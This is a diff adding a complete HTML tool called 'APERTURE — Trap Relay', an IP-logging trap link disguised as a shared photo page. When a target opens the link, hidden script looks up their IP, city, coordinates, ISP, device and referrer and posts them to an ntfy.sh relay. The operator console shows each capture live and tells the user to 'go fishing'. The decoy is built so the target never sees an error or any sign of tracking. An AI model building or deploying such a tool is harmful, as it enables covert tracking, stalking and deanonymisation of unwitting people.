@@ -1,0 +1,430 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1"/>
+<title>APERTURE — Trap Relay</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'><circle cx='12' cy='12' r='9' fill='none' stroke='%234ef0a5' stroke-width='2'/><circle cx='12' cy='12' r='2' fill='%234ef0a5'/></svg>"/>
+<link rel="preconnect" href="https://fonts.googleapis.com"/>
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin/>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet"/>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{
+  --bg:#04100b; --panel:#06130e; --line:#122b20; --line2:#1f4534;
+  --txt:#d3e6dc; --dim:#5c7f6e; --dim2:#33584a; --acc:#4ef0a5; --hot:#c8ffe6; --err:#ff6e5e;
+}
+html,body{height:100%}
+body{background:var(--bg);color:var(--txt);font-family:"JetBrains Mono",monospace;font-size:13px;overflow:hidden}
+body::after{content:"";position:fixed;inset:0;pointer-events:none;z-index:60;
+  background:repeating-linear-gradient(to bottom,rgba(0,0,0,.14) 0 1px,transparent 1px 3px);opacity:.5}
+
+.frame{height:100vh;display:grid;grid-template-rows:54px minmax(0,1fr) 44px}
+header{display:flex;align-items:center;justify-content:space-between;border-bottom:1px solid var(--line);padding:0 18px;gap:16px}
+.brand{display:flex;align-items:center;gap:12px;min-width:0}
+.brand svg{color:var(--acc);flex:none}
+.brand .name{font-family:"Space Grotesk",sans-serif;font-weight:700;font-size:17px;letter-spacing:.22em;color:var(--hot);white-space:nowrap}
+.brand .sub{font-size:10px;letter-spacing:.28em;color:var(--dim);white-space:nowrap}
+.head-right{display:flex;align-items:center;gap:22px;white-space:nowrap}
+.clock{font-size:11px;letter-spacing:.1em}
+.link{display:flex;align-items:center;gap:8px;font-size:10px;letter-spacing:.2em;color:var(--acc)}
+.led{width:7px;height:7px;background:var(--acc);border-radius:50%;animation:blink 1.6s steps(2) infinite}
+.led.err{background:var(--err)}
+@keyframes blink{50%{opacity:.15}}
+.sndbtn{background:transparent;border:1px solid var(--line2);color:var(--dim);font:inherit;font-size:10px;letter-spacing:.2em;padding:5px 10px;cursor:pointer}
+.sndbtn.on{color:var(--acc);border-color:var(--acc)}
+.sndbtn:hover{border-color:var(--acc);color:var(--acc)}
+
+main{display:grid;grid-template-columns:minmax(330px,400px) minmax(0,1fr);min-height:0}
+.panel{background:var(--panel);overflow-y:auto;border-right:1px solid var(--line)}
+.panel::-webkit-scrollbar,.caps::-webkit-scrollbar{width:6px}
+.panel::-webkit-scrollbar-thumb,.caps::-webkit-scrollbar-thumb{background:var(--line2)}
+.panel-in{padding:18px 20px 22px;display:flex;flex-direction:column;gap:16px}
+.p-head{font-size:10px;letter-spacing:.3em;color:var(--dim);display:flex;justify-content:space-between}
+.p-head b{color:var(--txt);font-weight:500}
+
+.topic-box{border:1px solid var(--line2);padding:12px 14px}
+.topic-label{font-size:9px;letter-spacing:.3em;color:var(--dim2);margin-bottom:6px}
+.topic-code{font-size:22px;font-weight:700;color:var(--hot);letter-spacing:.08em}
+
+.link-row{display:flex;align-items:stretch;border:1px solid var(--line2)}
+.link-row:focus-within{border-color:var(--acc)}
+.link-row input{flex:1;min-width:0;background:transparent;border:0;outline:0;color:var(--txt);font:inherit;font-size:11px;padding:10px 12px}
+.link-row button{background:transparent;border:0;border-left:1px solid var(--line2);color:var(--acc);font:inherit;font-size:10px;letter-spacing:.2em;padding:0 16px;cursor:pointer}
+.link-row button:hover{background:var(--acc);color:#032015}
+
+.qr{display:block;margin:2px auto;border:1px solid var(--line2);width:220px;height:220px;background:#06130e}
+.hint{font-size:10px;line-height:1.9;letter-spacing:.05em;color:var(--dim)}
+.hint b{color:var(--acc);font-weight:500}
+
+.btn-row{display:flex;gap:10px}
+.gbtn{flex:1;padding:11px 0;background:transparent;border:1px solid var(--line2);color:var(--dim);font:inherit;font-size:10px;letter-spacing:.22em;cursor:pointer;transition:all .15s}
+.gbtn:hover{border-color:var(--acc);color:var(--acc)}
+.gbtn:active{background:var(--acc);color:#032015}
+.gbtn.warn:hover{border-color:var(--err);color:var(--err)}
+.gbtn.warn:active{background:var(--err);color:#200805}
+
+.calls-wrap{display:flex;flex-direction:column;min-height:0}
+.caps{flex:1;overflow-y:auto;min-height:0;padding:14px 18px}
+.caps-head{display:flex;justify-content:space-between;align-items:baseline;margin:2px 4px 12px;font-size:10px;letter-spacing:.3em;color:var(--dim)}
+.caps-head b{color:var(--hot);font-weight:700;font-size:13px}
+.empty{color:var(--dim2);font-size:11px;letter-spacing:.14em;text-align:center;padding:48px 0}
+
+.cap{border:1px solid var(--line);border-bottom:0;cursor:pointer;transition:background .15s}
+.cap:last-child{border-bottom:1px solid var(--line)}
+.cap:hover{background:#081912}
+.cap.origin,.cap.test{opacity:.7}
+.cap-main{display:grid;grid-template-columns:64px minmax(120px,1fr) minmax(0,1.1fr) minmax(0,.9fr) 70px;gap:12px;align-items:center;padding:11px 14px}
+.cap.open{background:#081912;border-left:2px solid var(--acc)}
+.cap .ct{font-size:10px;color:var(--dim2);letter-spacing:.05em}
+.cap .cip{font-size:14px;font-weight:700;color:var(--hot);word-break:break-all}
+.cap .cloc,.cap .cdev{font-size:10.5px;color:var(--dim);letter-spacing:.04em;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.cap .ctag{font-size:9px;letter-spacing:.2em;color:var(--dim2);text-align:right}
+.cap.open .ctag{color:var(--acc)}
+.detail{display:none;grid-template-columns:repeat(2,1fr);gap:0 24px;padding:4px 14px 14px 90px;border-top:1px dashed var(--line)}
+.cap.open .detail{display:grid}
+.dpair{border-bottom:1px solid var(--line);padding:7px 0 6px}
+.dpair dt{font-size:9px;letter-spacing:.24em;color:var(--dim2);margin-bottom:3px}
+.dpair dd{font-size:11.5px;color:var(--txt);word-break:break-word}
+
+footer{border-top:1px solid var(--line);display:flex;align-items:center;justify-content:space-between;padding:0 18px;font-size:10px;letter-spacing:.12em;color:var(--dim);gap:16px}
+footer .dotf{color:var(--acc)}
+
+#toast{position:fixed;right:20px;bottom:56px;z-index:80;background:#081410;border:1px solid var(--acc);border-left:3px solid var(--acc);color:var(--hot);font-size:11px;letter-spacing:.14em;padding:11px 16px;max-width:340px;opacity:0;transform:translateY(8px);pointer-events:none;transition:all .25s}
+#toast.show{opacity:1;transform:none}
+#toast.warn{border-color:var(--err);color:var(--err)}
+
+#pingfx{position:fixed;inset:0;pointer-events:none;z-index:70;display:grid;place-items:center;opacity:0}
+#pingfx.go{animation:pf .7s ease-out}
+#pingfx .r{width:60px;height:60px;border:1px solid var(--acc);border-radius:50%}
+@keyframes pf{0%{opacity:.9;transform:scale(.4)}100%{opacity:0;transform:scale(3)}}
+
+/* -------- victim / decoy view -------- */
+body.trap{overflow:auto}
+body.trap::after{opacity:.25}
+#trapView{display:none;min-height:100vh;place-items:center;padding:32px}
+body.trap #opView,body.trap header,body.trap footer{display:none}
+body.trap #trapView{display:grid}
+.tcard{width:min(560px,100%);border:1px solid var(--line2);background:var(--panel);padding:22px}
+.tcap{font-size:10px;letter-spacing:.3em;color:var(--dim);margin-bottom:14px;display:flex;justify-content:space-between}
+.tphoto{position:relative;aspect-ratio:3/2;background:#081912;overflow:hidden}
+.tphoto img{position:absolute;inset:0;width:100%;height:100%;object-fit:cover;opacity:0;transition:opacity .6s}
+.tphoto img.on{opacity:1}
+.tphoto .shimmer{position:absolute;inset:0;background:linear-gradient(100deg,transparent 30%,rgba(78,240,165,.07) 50%,transparent 70%) #081912;background-size:200% 100%;animation:shm 1.2s linear infinite}
+.tphoto .shimmer.off{display:none}
+@keyframes shm{from{background-position:120% 0}to{background-position:-80% 0}}
+.tmeta{font-size:10px;letter-spacing:.1em;color:var(--dim2);margin-top:12px}
+
+@media(max-width:900px){
+  body{overflow:auto}
+  .frame{height:auto}
+  main{grid-template-columns:1fr}
+  .panel{border-right:0;border-bottom:1px solid var(--line)}
+  .caps{max-height:70vh}
+  .cap-main{grid-template-columns:60px 1fr 70px}
+  .cap .cdev{display:none}
+  .cap.open .cdev{display:block}
+  .detail{padding-left:14px}
+}
+</style>
+</head>
+<body>
+<div class="frame" id="opView">
+  <header>
+    <div class="brand">
+      <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+        <circle cx="12" cy="12" r="7"/><path d="M12 2v4M12 18v4M2 12h4M18 12h4"/><circle cx="12" cy="12" r="1.6" fill="currentColor" stroke="none"/>
+      </svg>
+      <div>
+        <div class="name">APERTURE</div>
+        <div class="sub">TRAP RELAY</div>
+      </div>
+    </div>
+    <div class="head-right">
+      <span class="clock" id="utc">00:00:00 UTC</span>
+      <button class="sndbtn on" id="snd" title="Alert blip">SND ON</button>
+      <span class="link"><i class="led" id="led"></i><span id="linkTxt">SYNCING</span></span>
+    </div>
+  </header>
+
+  <main>
+    <section class="panel">
+      <div class="panel-in">
+        <div class="p-head"><b>SESSION</b><span>RL-01</span></div>
+
+        <div class="topic-box">
+          <div class="topic-label">RELAY CHANNEL</div>
+          <div class="topic-code" id="topic">···</div>
+        </div>
+
+        <div>
+          <div class="topic-label" style="margin:0 0 6px">TRAP LINK — SEND THIS</div>
+          <div class="link-row">
+            <input id="linkBox" readonly spellcheck="false"/>
+            <button id="copyLink">COPY</button>
+          </div>
+        </div>
+
+        <img class="qr" id="qr" alt="QR code of trap link"/>
+
+        <p class="hint">
+          Anyone who opens the trap link is logged here instantly — IP, ISP, city, device and referrer.
+          The link shows them an innocuous photo page. Opening this file normally = operator console.
+        </p>
+
+        <div class="btn-row">
+          <button class="gbtn warn" id="newSess">NEW SESSION</button>
+          <button class="gbtn" id="testPing">TEST PING</button>
+        </div>
+        <div class="btn-row">
+          <button class="gbtn warn" id="clear">PURGE LOG</button>
+        </div>
+      </div>
+    </section>
+
+    <section class="calls-wrap">
+      <div class="caps-head"><span>CAPTURE LOG</span><b id="capCount">00</b></div>
+      <div class="caps" id="caps"><div class="empty" id="emptyMsg">NO CAPTURES — SEND THE TRAP LINK</div></div>
+    </section>
+  </main>
+
+  <footer>
+    <span>RELAY <span class="dotf">ntfy.sh</span> / <span id="ftTopic">···</span></span>
+    <span>CLICK A ROW TO EXPAND</span>
+  </footer>
+</div>
+
+<!-- victim decoy view -->
+<div id="trapView">
+  <div class="tcard">
+    <div class="tcap"><span>SHARED WITH YOU</span><span>IMG_2841</span></div>
+    <div class="tphoto">
+      <div class="shimmer" id="shim"></div>
+      <img id="photoImg" alt="shared photo"/>
+    </div>
+    <div class="tmeta">IMG_2841.jpg · 720 × 480 · sent just now</div>
+  </div>
+</div>
+
+<div id="toast"></div>
+<div id="pingfx"><div class="r"></div></div>
+
+<script>
+"use strict";
+const $ = id => document.getElementById(id);
+const state = { topic:null, caps:0, muted:false };
+
+/* ---------- shared ---------- */
+let toastT;
+function toast(msg,warn){
+  const t=$("toast"); t.textContent=msg; t.className="show"+(warn?" warn":"");
+  clearTimeout(toastT); toastT=setTimeout(()=>t.className="",2600);
+}
+const CHARS="!<>-_\\/[]{}—=+*^?#·";
+function scramble(el,text,cls){
+  clearInterval(el._si);
+  if(!text){el._si=null;el.textContent="···";return;}
+  let frame=0; const total=Math.max(10,text.length+8);
+  el._si=setInterval(()=>{
+    frame++;
+    const reveal=Math.floor((frame/total)*text.length*1.4);
+    let out=text.slice(0,reveal);
+    for(let i=reveal;i<text.length;i++)out+=text[i]===" "?" ":CHARS[(Math.random()*CHARS.length)|0];
+    el.textContent=out;
+    if(frame>=total*.75){clearInterval(el._si);el._si=null;el.textContent=text;}
+  },32);
+  if(cls!==undefined)el.className=cls;
+}
+let AC=null;
+function blip(){
+  if(state.muted)return;
+  try{
+    AC=AC||new (window.AudioContext||window.webkitAudioContext)();
+    if(AC.state==="suspended")AC.resume();
+    const t=AC.currentTime;
+    [[880,0],[1318.5,.09]].forEach(([f,off])=>{
+      const o=AC.createOscillator(),g=AC.createGain();
+      o.type="sine";o.frequency.value=f;
+      g.gain.setValueAtTime(.07,t+off);
+      g.gain.exponentialRampToValueAtTime(.0001,t+off+.22);
+      o.connect(g).connect(AC.destination);o.start(t+off);o.stop(t+off+.22);
+    });
+  }catch(e){}
+}
+function tick(){ $("utc").textContent=new Date().toISOString().substr(11,8)+" UTC"; }
+setInterval(tick,250); tick();
+
+function newTopic(){ return "ap-"+[...crypto.getRandomValues(new Uint8Array(4))].map(b=>b.toString(16).padStart(2,"0")).join(""); }
+function parseUA(ua){
+  const os=/Windows NT/.test(ua)?"Windows":/Android/.test(ua)?"Android":/iPhone|iPad/.test(ua)?"iOS":/Mac OS X/.test(ua)?"macOS":/Linux|X11/.test(ua)?"Linux":"?";
+  const br=/Edg\//.test(ua)?"Edge":/OPR\//.test(ua)?"Opera":/Chrome\//.test(ua)?"Chrome":/Firefox\//.test(ua)?"Firefox":/Safari\//.test(ua)?"Safari":"?";
+  return br+" · "+os;
+}
+
+/* ================= ROUTING ================= */
+const m=location.hash.match(/^#t\/(ap-[0-9a-f]+)/);
+window.addEventListener("hashchange",()=>location.reload());
+if(m) initTrap(m[1]); else initOperator();
+
+/* ================= OPERATOR ================= */
+function setLink(ok){
+  $("led").className="led"+(ok?"":" err");
+  $("linkTxt").textContent=ok?"RELAY LIVE":"RELAY DOWN";
+}
+function initOperator(){
+  let topic=localStorage.getItem("ap-topic");
+  if(!topic){ topic=newTopic(); localStorage.setItem("ap-topic",topic); }
+  state.topic=topic;
+
+  $("topic").textContent=topic;
+  $("ftTopic").textContent=topic;
+  const link=location.href.split("#")[0]+"#t/"+topic;
+  $("linkBox").value=link;
+  $("qr").src="https://api.qrserver.com/v1/create-qr-code/?size=220x220&margin=6&bgcolor=06130e&color=4ef0a5&data="+encodeURIComponent(link);
+
+  listen(topic);
+  originLookup(); // log this terminal as reference row
+
+  $("copyLink").addEventListener("click",async()=>{
+    try{ await navigator.clipboard.writeText(link); }
+    catch{
+      const ta=document.createElement("textarea");ta.value=link;
+      document.body.appendChild(ta);ta.select();document.execCommand("copy");ta.remove();
+    }
+    toast("TRAP LINK COPIED — GO FISHING");
+  });
+  $("newSess").addEventListener("click",()=>{
+    localStorage.setItem("ap-topic",newTopic());
+    toast("NEW SESSION GENERATED"); setTimeout(()=>location.reload(),500);
+  });
+  $("clear").addEventListener("click",()=>{
+    document.querySelectorAll(".cap").forEach(el=>el.remove());
+    state.caps=0; $("capCount").textContent="00";
+    $("emptyMsg")||$("caps").insertAdjacentHTML("beforeend",'<div class="empty" id="emptyMsg">NO CAPTURES — SEND THE TRAP LINK</div>');
+    toast("LOG PURGED");
+  });
+  $("testPing").addEventListener("click",async()=>{
+    const fake={
+      v:1, ts:Date.now(), test:true,
+      ip:(Math.floor(Math.random()*200)+10)+"."+(Math.floor(Math.random()*250))+"."+(Math.floor(Math.random()*250))+"."+(Math.floor(Math.random()*250)),
+      country:"TESTLAND", cc:"TT", city:"Null Island", region:"—", postal:"—",
+      lat:0, lon:0, isp:"Test Telecom", asn:"AS64512 · Test Org", tz:"UTC",
+      ua:navigator.userAgent, lang:navigator.language,
+      screen:screen.width+"×"+screen.height, platform:navigator.platform||"—",
+      ref:"end-to-end pipeline check"
+    };
+    try{ await fetch("https://ntfy.sh/"+state.topic,{method:"POST",body:JSON.stringify(fake)}); }
+    catch(e){ toast("TEST PING FAILED — CHECK NETWORK",true); }
+  });
+  $("snd").addEventListener("click",()=>{
+    state.muted=!state.muted;
+    $("snd").textContent=state.muted?"SND OFF":"SND ON";
+    $("snd").classList.toggle("on",!state.muted);
+  });
+}
+function listen(topic){
+  const es=new EventSource("https://ntfy.sh/"+topic+"/sse");
+  es.onopen=()=>setLink(true);
+  es.onerror=()=>setLink(false);
+  es.onmessage=e=>{
+    let env; try{ env=JSON.parse(e.data); }catch{ return; }
+    if(!env||env.event!=="message")return;
+    let p; try{ p=JSON.parse(env.message); }catch{ return; }
+    if(p&&p.v===1&&!p.silent) addCap(p);
+  };
+}
+async function originLookup(){
+  try{
+    const d=await (await fetch("https://ipwho.is/")).json();
+    if(d&&d.ip!=null) addCap({
+      v:1, ts:Date.now(), origin:true, ip:d.ip,
+      country:d.country||"?", cc:d.country_code||"", city:d.city, region:d.region, postal:d.postal,
+      lat:d.latitude, lon:d.longitude, isp:d.connection&&d.connection.isp,
+      asn:d.connection&&d.connection.asn?("AS"+d.connection.asn+" · "+(d.connection.org||"")):null,
+      tz:d.timezone&&d.timezone.id, ua:navigator.userAgent, lang:navigator.language,
+      screen:screen.width+"×"+screen.height, platform:navigator.platform, ref:"this terminal"
+    },true);
+  }catch(e){}
+}
+function addCap(p,isLocal){
+  const em=$("emptyMsg"); if(em)em.remove();
+  state.caps++; $("capCount").textContent=String(state.caps).padStart(2,"0");
+
+  const t=new Date(p.ts||Date.now());
+  const hhmmss=t.toTimeString().substr(0,8);
+  const row=document.createElement("div");
+  row.className="cap"+(p.origin?" origin":"")+(p.test?" test":"");
+
+  const loc=[p.city,p.country].filter(Boolean).join(", ")||"—";
+  const dev=p.ua?parseUA(p.ua):"—";
+  const tag=p.origin?"ORIGIN":p.test?"TEST":"CAPTURE";
+
+  row.innerHTML=
+    '<div class="cap-main">'+
+      '<span class="ct">'+hhmmss+'</span>'+
+      '<span class="cip"></span>'+
+      '<span class="cloc">'+(p.cc?p.cc+" · ":"")+loc+'</span>'+
+      '<span class="cdev">'+dev+'</span>'+
+      '<span class="ctag">'+tag+' ▾</span>'+
+    '</div>'+
+    '<dl class="detail">'+
+      dpair("REGION",p.region)+dpair("POSTAL",p.postal)+
+      dpair("COORDS",(p.lat!=null?p.lat.toFixed(3)+", "+p.lon.toFixed(3):null))+
+      dpair("ISP",p.isp)+
+      dpair("ORG / ASN",p.asn)+dpair("TIMEZONE",p.tz)+
+      dpair("REFERRER",p.ref)+dpair("SCREEN",p.screen)+
+      dpair("PLATFORM",p.platform)+dpair("LANGUAGE",p.lang)+
+      dpair("USER AGENT",p.ua)+
+    '</dl>';
+  $("caps").appendChild(row);
+  scramble(row.querySelector(".cip"),p.ip||"UNKNOWN","cip");
+  row.querySelector(".cap-main").addEventListener("click",()=>row.classList.toggle("open"));
+
+  if(!isLocal&&!p.origin){
+    blip();
+    const fx=$("pingfx"); fx.classList.remove("go"); void fx.offsetWidth; fx.classList.add("go");
+    row.scrollIntoView({behavior:"smooth",block:"nearest"});
+    toast("SIGNAL CAPTURED — "+(p.ip||"UNKNOWN"));
+  }
+}
+function dpair(k,v){
+  return '<div class="dpair"><dt>'+k+'</dt><dd'+(v?'':' class="unset"')+'>'+(v||"—")+'</dd></div>';
+}
+
+/* ================= VICTIM / TRAP ================= */
+async function initTrap(topic){
+  document.body.classList.add("trap");
+  document.title="IMG_2841.jpg";
+
+  const seed=topic+Math.floor(Math.random()*99);
+  const img=$("photoImg");
+  img.src="https://picsum.photos/seed/"+seed+"/720/480.jpg";
+  img.addEventListener("load",()=>{ $("shim").classList.add("off"); img.classList.add("on"); });
+  img.addEventListener("error",()=>{ $("shim").classList.add("off"); });
+
+  const payload={
+    v:1, ts:Date.now(),
+    ua:navigator.userAgent, lang:navigator.language,
+    screen:screen.width+"×"+screen.height,
+    platform:navigator.platform||null,
+    tz:(Intl.DateTimeFormat().resolvedOptions()||{}).timezone||null,
+    ref:document.referrer||null
+  };
+  try{
+    const d=await (await fetch("https://ipwho.is/")).json();
+    if(d&&d.ip!=null){
+      payload.ip=d.ip; payload.country=d.country; payload.cc=d.country_code;
+      payload.city=d.city; payload.region=d.region; payload.postal=d.postal;
+      payload.lat=d.latitude; payload.lon=d.longitude;
+      payload.isp=d.connection&&d.connection.isp;
+      payload.asn=d.connection&&d.connection.asn?("AS"+d.connection.asn+" · "+(d.connection.org||"")):null;
+    }
+  }catch(e){}
+  try{
+    await fetch("https://ntfy.sh/"+topic,
+      {method:"POST",body:JSON.stringify(payload),keepalive:true});
+  }catch(e){ /* silent — decoy must never show an error */ }
+}
+</script>
+</body>
+</html>
